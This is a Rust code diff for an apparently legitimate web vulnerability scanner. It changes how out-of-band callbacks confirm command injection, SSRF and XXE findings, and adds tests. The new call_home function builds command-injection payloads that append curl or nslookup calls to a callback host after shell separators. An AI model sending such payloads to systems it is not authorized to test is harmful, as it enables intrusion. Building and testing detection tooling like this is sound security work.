@@ -14,6 +14,7 @@
 //! parsing / OpenAPI ingestion / JS analysis) and passed in per endpoint.
 
 use crate::engine::{AuthSpec, OastSpec};
+use crate::oast::Callback;
 use crate::probe::{
     self, Resp, is_server_error, json_typed, pct_decode, pct_encode, send, send_with, typed_default,
 };
@@ -201,10 +202,10 @@ const SLEEP_THRESHOLD_MS: u128 = 3800;
 /// Three seconds is far longer than a callback needs and far shorter than a
 /// worker can be spared. A target that cannot reach us in three seconds was
 /// never going to confirm this finding anyway.
-pub const OOB_CURL: &str = "curl -s --connect-timeout 2 --max-time 3";
+const OOB_CURL: &str = "curl -s --connect-timeout 2 --max-time 3";
 /// BIND's nslookup accepts `-timeout=`; busybox ignores unknown options rather
 /// than failing, so this is safe on both.
-pub const OOB_NSLOOKUP: &str = "nslookup -timeout=2";
+const OOB_NSLOOKUP: &str = "nslookup -timeout=2";
 
 pub const CMDI_ECHO_A: u64 = 199_933;
 pub const CMDI_ECHO_B: u64 = 314_573;
@@ -244,8 +245,106 @@ const DEFAULT_TASKS: usize = 6;
 pub struct PendingOob {
     /// The per-payload label inside the callback hostname.
     pub marker: String,
-    /// Emitted verbatim if that marker calls back.
+    /// Emitted verbatim if the callback this waits for comes.
     pub finding: Value,
+    pub needs: Needs,
+}
+
+/// Which callback under a payload's marker proves its finding.
+///
+/// A mail scanner, a link preview or a security gateway looks up and fetches the hosts it
+/// sees in text, so a callback alone does not say who made it.
+pub enum Needs {
+    /// Any.
+    Callback,
+    /// One to a host with a label only a shell could have written. See [`call_home`].
+    Shell,
+    /// A request. A name that was looked up and never requested is a finding of its own.
+    Request { looked_up: Value },
+}
+
+impl PendingOob {
+    /// The finding `callbacks` prove, if they prove one.
+    pub fn proven<'a>(&'a self, callbacks: &[Callback]) -> Option<&'a Value> {
+        if self.answered(callbacks) {
+            return Some(&self.finding);
+        }
+        match &self.needs {
+            Needs::Request { looked_up } if self.called(callbacks) => Some(looked_up),
+            _ => None,
+        }
+    }
+
+    fn called(&self, callbacks: &[Callback]) -> bool {
+        callbacks.iter().any(|c| c.host.contains(&self.marker))
+    }
+
+    fn answered(&self, callbacks: &[Callback]) -> bool {
+        callbacks
+            .iter()
+            .filter(|c| c.host.contains(&self.marker))
+            .any(|c| match self.needs {
+                Needs::Callback => true,
+                Needs::Shell => c
+                    .host
+                    .split('.')
+                    .any(|label| label == CMD_OS || label.parse() == Ok(CMDI_ECHO_A * CMDI_ECHO_B)),
+                Needs::Request { .. } => c.requested,
+            })
+    }
+}
+
+/// The callbacks for what a pass parked, collected once at its end.
+///
+/// The waits are the grace period for a target that queues its outbound requests. They end
+/// with the first callback, unless one came that is not yet the proof its finding needs: a
+/// lookup arrives before the request it is made for.
+pub async fn collect_callbacks(
+    oc: &crate::oast::OastClient,
+    http: &Client,
+    reg: &crate::oast::OastReg,
+    pending: &[PendingOob],
+) -> Vec<Callback> {
+    let mut callbacks = Vec::new();
+    for wait in [0u64, 2000, 4000] {
+        if wait > 0 {
+            tokio::time::sleep(Duration::from_millis(wait)).await;
+        }
+        callbacks.extend(oc.callbacks(http, reg).await);
+        let more_to_come = pending
+            .iter()
+            .any(|p| p.called(&callbacks) && !p.answered(&callbacks));
+        if !callbacks.is_empty() && !more_to_come {
+            break;
+        }
+    }
+    callbacks
+}
+
+/// What `%OS%` is in every Windows command prompt, as the callback server writes it.
+const CMD_OS: &str = "windows_nt";
+
+/// The payloads that make a shell call `host` home, started by `sep`.
+///
+/// Each host gets one more label in front, which a shell has to work out: the product of
+/// two numbers, or on Windows a variable. A component that only finds the address in the
+/// text has the label as it was sent, or drops it.
+pub fn call_home(sep: &str, host: &str) -> Vec<String> {
+    let close = match sep {
+        "$(" => ")",
+        "`" => "`",
+        _ => "",
+    };
+    let product = format!("$(({CMDI_ECHO_A}*{CMDI_ECHO_B}))");
+    let mut commands = vec![
+        format!("{sep}{OOB_CURL} http://{product}.{host}/c{close}"),
+        format!("{sep}{OOB_NSLOOKUP} {product}.{host}{close}"),
+    ];
+    // The two separators a Windows command prompt knows.
+    if matches!(sep, "|" | "&&") {
+        commands.push(format!("{sep}{OOB_NSLOOKUP} %OS%.{host}"));
+    }
+    commands
 }
 
 pub type OobQueue = std::sync::Mutex<Vec<PendingOob>>;
@@ -977,21 +1076,12 @@ pub async fn run(mut params: InjectParams, tx: mpsc::UnboundedSender<Value>) {
                     pending.len()
                 )
             }));
-            let mut hosts: Vec<String> = Vec::new();
-            for wait in [0u64, 2000, 4000] {
-                if wait > 0 {
-                    tokio::time::sleep(Duration::from_millis(wait)).await;
-                }
-                hosts = oc.poll_hosts(http, reg).await;
-                if !hosts.is_empty() {
-                    break;
-                }
-            }
-            for p in pending {
-                if hosts.iter().any(|h| h.contains(&p.marker))
-                    && seen_once(&found_seen, finding_identity(&p.finding))
+            let callbacks = collect_callbacks(oc, http, reg, &pending).await;
+            for p in &pending {
+                if let Some(proven) = p.proven(&callbacks)
+                    && seen_once(&found_seen, finding_identity(proven))
                 {
-                    let _ = tx.send(json!({"type":"finding","data": p.finding}));
+                    let _ = tx.send(json!({"type":"finding","data": proven}));
                     found += 1;
                 }
             }
@@ -2817,25 +2907,9 @@ async fn probe_cmdi(
     if let (Some(oc), Some(reg), Some(q)) = (oast, oob_reg, oob_queue) {
         let (host, marker) = oc.host_marked(reg);
         for &sep in &separators {
-            let close = if sep == "$(" {
-                ")"
-            } else if sep == "`" {
-                "`"
-            } else {
-                ""
-            };
-            let _ = send_site(
-                client,
-                site,
-                &format!("{base}{sep}{OOB_CURL} http://{host}/c{close}"),
-            )
-            .await;
-            let _ = send_site(
-                client,
-                site,
-                &format!("{base}{sep}{OOB_NSLOOKUP} {host}{close}"),
-            )
-            .await;
+            for command in call_home(sep, &host) {
+                let _ = send_site(client, site, &format!("{base}{command}")).await;
+            }
         }
         if let Ok(mut v) = q.lock() {
             v.push(PendingOob {
@@ -2846,10 +2920,11 @@ async fn probe_cmdi(
                     "critical",
                     site,
                     format!(
-                        "A shell metacharacter + `curl`/`nslookup` injected into the {} produced an out-of-band callback -- the value is executed by a shell.",
+                        "A shell metacharacter + `curl`/`nslookup` injected into the {} produced an out-of-band callback to a host name that only a shell could complete: the payload names it with an expression (`$((a*b))`, or `%OS%` on Windows) and the callback came with its value -- the value is executed by a shell.",
                         site.where_label()
                     ),
                 ),
+                needs: Needs::Shell,
             });
         }
     }
@@ -3063,8 +3138,20 @@ async fn probe_ssrf(
     // Park it. One poll at the end of the pass decides whether the server
     // actually fetched our listener.
     if let Ok(mut v) = q.lock() {
+        let mut looked_up = finding(
+            "ssrf",
+            "Host name in a supplied URL looked up (out-of-band)",
+            "low",
+            site,
+            format!(
+                "The host name of a URL pointing at our out-of-band listener, supplied in the {}, was looked up, and no request followed. The server may be checking the address before it refuses it, or its outbound requests may be blocked. A fetch was not seen, so this is not a confirmed request forgery: see what the parameter does with an address the server can reach.",
+                site.where_label()
+            ),
+        );
+        looked_up["confidence"] = json!("tentative");
         v.push(PendingOob {
             marker,
+            needs: Needs::Request { looked_up },
             finding: finding(
                 "ssrf",
                 "Server-side request forgery (blind, OAST-confirmed)",
@@ -5477,6 +5564,180 @@ fn finding(class: &str, name: &str, severity: &str, site: &Site, detail: String)
         .build()
 }
 
+#[cfg(test)]
+mod callback_tests {
+    use super::boolean_oracle_tests::{r, site_of};
+    use super::*;
+    use crate::oast::fake::{Calls, registered};
+
+    fn direct() -> Client {
+        transport::build_client(Default::default(), &transport::Egress::Direct).expect("a client")
+    }
+
+    /// Run the command check against a target that calls the hosts `calls_for` gives for a
+    /// value, and return what the callbacks proved.
+    async fn cmdi_on(
+        calls_for: impl Fn(&str) -> Vec<(&'static str, String)> + Send + 'static,
+    ) -> Option<Value> {
+        let calls = Calls::default();
+        let (oc, reg, http) = registered(Arc::clone(&calls)).await;
+        let site = site_of(false, move |value, _| {
+            let made = calls_for(value).into_iter().map(|(p, host)| (0, p, host));
+            calls.lock().unwrap().extend(made);
+            r(200, "a comment")
+        });
+        let q = OobQueue::default();
+        let direct = direct();
+        let now = probe_cmdi(&direct, &site, true, Some(&oc), Some(&reg), Some(&q)).await;
+        assert_eq!(now, None);
+        let pending = q.into_inner().unwrap();
+        assert_eq!(pending.len(), 1);
+        let callbacks = collect_callbacks(&oc, &http, &reg, &pending).await;
+        assert!(!callbacks.is_empty(), "the target called");
+        pending[0].proven(&callbacks).cloned()
+    }
+
+    /// The host a command names, up to the end of its word or path.
+    fn named(value: &str) -> Option<&str> {
+        let host = value
+            .split([' ', '/'])
+            .find(|w| w.contains("oast.example"))?;
+        Some(host.trim_end_matches([')', '`']))
+    }
+
+    /// A target with no shell that looks up and fetches every address it finds in a text,
+    /// as a link preview does, runs no command: neither with the address as it stands, nor
+    /// with the part of it that is a host name.
+    #[tokio::test]
+    async fn an_address_found_in_text_is_not_a_command_that_ran() {
+        let as_sent = |host: &str| host.to_ascii_lowercase();
+        let host_only = |host: &str| {
+            let at = host.rfind([')', '%']).map_or(0, |i| i + 1);
+            host[at..].trim_start_matches('.').to_string()
+        };
+        let both: [fn(&str) -> String; 2] = [as_sent, host_only];
+        for host_of in both {
+            let found = cmdi_on(move |value| match named(value) {
+                Some(host) => vec![("dns", host_of(host)), ("http", host_of(host))],
+                None => Vec::new(),
+            })
+            .await;
+            assert_eq!(found, None);
+        }
+    }
+
+    /// A shell that runs the command is found by the lookup alone, on Unix and on Windows.
+    #[tokio::test]
+    async fn a_command_that_ran_is_found_by_what_the_shell_worked_out() {
+        let sum = format!("$(({CMDI_ECHO_A}*{CMDI_ECHO_B}))");
+        let product = (CMDI_ECHO_A * CMDI_ECHO_B).to_string();
+        for (written, run) in [(sum, product), ("%OS%".into(), "windows_nt".into())] {
+            let found = cmdi_on(move |value| {
+                let ran = value.replace(&written, &run);
+                match named(&ran) {
+                    Some(host) if ran != value => vec![("dns", host.to_string())],
+                    _ => Vec::new(),
+                }
+            })
+            .await
+            .unwrap_or_default();
+            assert_eq!(found["vuln_class"], "cmdi");
+            assert_eq!(found["severity"], "critical");
+        }
+    }
+
+    /// What came of `pending` when its host was looked up at once and, with `fetched`,
+    /// requested by the second poll.
+    async fn proven_by(pending: PendingOob, fetched: bool) -> Value {
+        let host = format!("abcdefghij0123456789{}.oast.example", pending.marker);
+        let calls = Calls::default();
+        calls.lock().unwrap().push((0, "dns", host.clone()));
+        if fetched {
+            calls.lock().unwrap().push((1, "http", host));
+        }
+        let (oc, reg, http) = registered(calls).await;
+        let pending = [pending];
+        let callbacks = collect_callbacks(&oc, &http, &reg, &pending).await;
+        pending[0].proven(&callbacks).cloned().unwrap_or_default()
+    }
+
+    async fn ssrf_pending() -> PendingOob {
+        let (oc, reg, _) = registered(Calls::default()).await;
+        let mut site = site_of(false, |_, _| r(200, "saved"));
+        site.param = "callback_url".into();
+        let q = OobQueue::default();
+        let none = std::sync::Mutex::default();
+        let direct = direct();
+        let now = probe_ssrf(
+            &direct,
+            None,
+            &site,
+            Some(&oc),
+            Some(&reg),
+            Some(&q),
+            &[],
+            &none,
+        )
+        .await;
+        assert_eq!(now, None);
+        q.into_inner()
+            .unwrap()
+            .pop()
+            .expect("one payload is parked")
+    }
+
+    async fn xxe_pending() -> PendingOob {
+        let (oc, reg, _) = registered(Calls::default()).await;
+        let site = site_of(false, |_, _| r(200, "<?xml version=\"1.0\"?><ok/>"));
+        let q = OobQueue::default();
+        let seen = SeenSet::default();
+        let direct = direct();
+        let now = crate::xml::probe(
+            &direct,
+            "POST",
+            &site.url,
+            Some(&oc),
+            Some(&reg),
+            Some(&q),
+            &seen,
+        )
+        .await;
+        assert_eq!(now, [] as [Value; 0]);
+        q.into_inner()
+            .unwrap()
+            .pop()
+            .expect("one payload is parked")
+    }
+
+    /// A name that was looked up is reported as that, and as a fetch only when a request
+    /// came, which it does after its own lookup.
+    #[tokio::test]
+    async fn a_lookup_is_not_reported_as_a_fetch() {
+        for (class, looked_up, fetched) in [
+            (
+                "ssrf",
+                proven_by(ssrf_pending().await, false).await,
+                proven_by(ssrf_pending().await, true).await,
+            ),
+            (
+                "xxe",
+                proven_by(xxe_pending().await, false).await,
+                proven_by(xxe_pending().await, true).await,
+            ),
+        ] {
+            assert_eq!(looked_up["vuln_class"], class);
+            assert_eq!(looked_up["confidence"], "tentative", "{looked_up}");
+            assert_ne!(looked_up["severity"], "high", "{looked_up}");
+            let said = looked_up["description"].as_str().unwrap_or_default();
+            assert!(said.contains("was looked up"), "{said}");
+
+            assert_eq!(fetched["vuln_class"], class);
+            assert_eq!(fetched["confidence"], "confirmed", "{fetched}");
+            assert_eq!(fetched["severity"], "high", "{fetched}");
+        }
+    }
+}
+
 pub(crate) fn query_param_names(url: &str) -> Vec<String> {
     let q = match url.split_once('?') {
         Some((_, q)) => q.split('#').next().unwrap_or(q),
@@ -5660,7 +5921,7 @@ mod scope_tests {
 mod boolean_oracle_tests {
     use super::*;
 
-    fn r(status: u16, body: &str) -> Resp {
+    pub(super) fn r(status: u16, body: &str) -> Resp {
         Resp {
             status,
             body: body.to_string(),
@@ -5770,7 +6031,7 @@ mod boolean_oracle_tests {
     /// A site on a listener that answers each request with what `answer` makes of the value
     /// it was sent, decoded, and of how many requests came before it. The value is a query
     /// parameter, or the field of a JSON body.
-    fn site_of(json: bool, answer: impl Fn(&str, u64) -> Resp + Send + 'static) -> Site {
+    pub(super) fn site_of(json: bool, answer: impl Fn(&str, u64) -> Resp + Send + 'static) -> Site {
         use std::io::{Read, Write};
         let l = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
         let port = l.local_addr().unwrap().port();
